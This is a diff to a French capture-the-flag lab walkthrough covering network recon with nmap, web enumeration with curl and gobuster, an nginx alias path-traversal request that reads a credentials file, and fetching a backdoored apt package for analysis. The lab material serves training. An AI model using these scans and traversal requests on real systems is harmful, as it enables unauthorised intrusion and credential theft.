@@ -19,27 +19,34 @@ Script : `attack/01_recon.sh`
 
 ```
 nmap -sn 10.10.100.0/24
-nmap -sV -p- --open 10.10.100.10 10.10.100.20
+nmap -sV -p- --open 10.10.100.30 10.10.100.20
+nmap -p 443 --script ssl-cert 10.10.100.30
 ```
 
-Resultat attendu : le serveur web (80/tcp) et le bastion SSH (22/tcp) sont decouverts dans la DMZ.
-Ce balayage genere un pic de flux rejetes par VyOS et de reponses 4xx, visible dans Grafana.
+Resultat attendu : le load balancer HAProxy (80 et 443/tcp) et le bastion SSH (22/tcp). Le serveur web
+n'est pas joignable directement depuis le VLAN users. Le certificat TLS du load balancer revele les
+noms servis : `apt.ctf.local` et `grafana.ctf.local`. Le poste attaquant les resout grace aux
+entrees ajoutees a son `/etc/hosts` et fait confiance a la CA du lab.
+
+Ce balayage genere un pic de flux rejetes par VyOS, visible dans Grafana.
 
 ## Etape 2 - Exploration du service web
 
 Script : `attack/02_enum_web.sh`
 
 ```
-curl -s http://10.10.100.10/
-gobuster dir -u http://10.10.100.10 -w wordlist.txt      # ou repli curl
-curl -s http://10.10.100.10/repo/
-curl -s http://10.10.100.10/files/
+curl -s https://apt.ctf.local/
+gobuster dir -u https://apt.ctf.local -w wordlist.txt      # ou repli curl
+curl -s https://apt.ctf.local/debian/
+curl -s https://apt.ctf.local/files/
+curl -s -o /dev/null -w '%{http_code}' https://grafana.ctf.local/   # 403 depuis users
 ```
 
 On decouvre :
 
-- le depot `/repo/` qui liste le paquet `apt-helper_1.0_all.deb` ;
-- le partage `/files/` dont les notes mentionnent un dossier `secret` voisin.
+- le depot apt `/debian/` (listable) et les instructions pour l'ajouter a un poste ;
+- le partage `/files/` dont les notes mentionnent un dossier `secret` voisin ;
+- que Grafana est refuse depuis le VLAN users.
 
 ## Etape 3 - Exploitation web
 
@@ -48,25 +55,34 @@ Script : `attack/03_exploit_web.sh`
 ### 3a. Path traversal (mauvaise config alias)
 
 ```
-curl -s "http://10.10.100.10/files../secret/creds.txt"
+curl -s --path-as-is "https://apt.ctf.local/files../secret/creds.txt"
 ```
 
-Le fichier contient le **flag 1** et le compte du bastion, mais plus son mot de passe :
+HAProxy transmet le chemin tel quel : la mauvaise configuration de nginx reste exploitable a travers
+le load balancer. Le fichier contient le **flag 1** et le compte du bastion, mais plus son mot de
+passe :
 
 ```
 flag{gl4ce_alias_tr4versal_dmz}
 user     : deploy
 password : retire de ce fichier, il est desormais embarque dans le paquet
-           apt-helper du depot /repo/ (script de post-installation)
+           apt-helper du depot apt.ctf.local (script de post-installation)
 ```
 
 La variante encodee `/files%2e%2e/secret/creds.txt` fonctionne aussi (nginx decode l'URI).
 
-### 3b. Analyse du paquet backdoore
+### 3b. Recuperation et analyse du paquet backdoore
+
+Le depot est un vrai depot apt signe : on l'ajoute au poste attaquant et on telecharge le paquet
+avec apt, sans l'installer.
 
 ```
-curl -s -o apt-helper.deb http://10.10.100.10/repo/apt-helper_1.0_all.deb
-dpkg-deb -e apt-helper.deb ./control
+curl -fsS -o /etc/apt/keyrings/ctf.gpg https://apt.ctf.local/debian/ctf-archive-keyring.gpg
+echo "deb [signed-by=/etc/apt/keyrings/ctf.gpg] https://apt.ctf.local/debian bookworm main" \
+  > /etc/apt/sources.list.d/ctf.list
+apt-get update
+apt-get download apt-helper
+dpkg-deb -e apt-helper_1.0_all.deb ./control
 cat ./control/postinst
 ```
 
